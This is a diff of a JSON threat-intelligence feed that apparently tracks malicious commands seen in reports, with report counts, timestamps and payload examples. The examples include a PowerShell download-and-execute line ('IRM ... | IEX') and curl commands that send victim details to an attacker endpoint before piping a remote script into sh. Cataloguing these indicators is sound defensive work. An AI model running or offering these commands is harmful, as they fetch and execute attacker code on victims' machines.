@@ -349,11 +349,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 8,
-    "ReportCount": 227,
-    "FirstSeen": "2026-11-25T03:38:55.024000+00:00",
-    "LastSeen": "2026-12-02T02:56:07.760000+00:00",
+    "ReportCount": 229,
+    "FirstSeen": "2026-11-25T09:33:48.278000+00:00",
+    "LastSeen": "2026-12-02T03:24:20.937000+00:00",
     "ReportIds": [
-      "cmwvkqpwc0f2d0nmlhlwvocin",
       "cmwvxf3vm0g3x0nmlspmepj55",
       "cmwwbv3ha0j820nml8gy9rxse",
       "cmwwbvyrq0j8s0nml0zzkgyv1",
@@ -579,7 +578,10 @@
       "cmx5j592y08p20oml035xy80k",
       "cmx5j5ov508s70oml7m99yh3j",
       "cmx5j5tuc08sq0omlb22jqiyo",
-      "cmx5janm708vs0omllbwuacft"
+      "cmx5janm708vs0omllbwuacft",
+      "cmx5jiu8x09870omlfih20nak",
+      "cmx5jk58r099p0oml2ry2ta7q",
+      "cmx5kay2q09o30oml03jdmxwh"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/mintrocket36/dc35c65b-ed88-4ab5-ae42-4639f/-/raw/main/b57a69a8-ce45-44e6-868a-486148 | IEX",
@@ -594,20 +596,22 @@
   },
   {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
-    "DistinctPayloadCount": 6,
-    "ReportCount": 6,
+    "DistinctPayloadCount": 7,
+    "ReportCount": 7,
     "FirstSeen": "2026-11-27T07:53:49.283000+00:00",
-    "LastSeen": "2026-12-01T21:27:09.846000+00:00",
+    "LastSeen": "2026-12-02T03:24:49.351000+00:00",
     "ReportIds": [
       "cmwyoq8bi0i480omli8mkrp4k",
       "cmwz31kbe0igo0oml2iq6jdj3",
       "cmx0tpn5g012i0omlzs16fngr",
       "cmx1axp5l09zu0omlgg924jx0",
       "cmx22708q01ic0oml5ab8ybod",
-      "cmx57jlqx06od0oml9fu8truu"
+      "cmx57jlqx06od0oml9fu8truu",
+      "cmx5kbk0309ot0oml9zaeeado"
     ],
     "PayloadExamples": [
       "curl -sL -d \"id=03c92c6d-3548-434e-8d4e-829be88cd13f&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fvdspsabha[.]org%2F&os=Linux%20x86_64&lastVisitAt=2026-11-28T19%3A47%3A30.619Z&lastShellAt=2026-11-28T19%3A47%3A30.619Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+      "curl -sL -d \"id=19f3ad69-9edf-48fd-bbfd-f57709ea52b9&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fsingleandmighty[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-02T03%3A24%3A35.614Z&lastShellAt=2026-12-02T03%3A24%3A35.614Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=450523a1-8869-470a-a865-c3ecd451a7a4&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fstaging[.]smilesbydelivery[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T14%3A33%3A10.700Z&lastShellAt=2026-11-27T14%3A33%3A10.700Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=8ea5ff56-2776-4552-a51d-e66caacd12fe&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Frajasulphur[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T16%3A32%3A44.926Z&lastShellAt=2026-11-29T16%3A32%3A44.926Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=c3ce6ff9-62d8-4db8-abc8-456006e2de46&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]isuzucorluservis[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T07%3A52%3A28.414Z&lastShellAt=2026-11-27T07%3A52%3A28.414Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
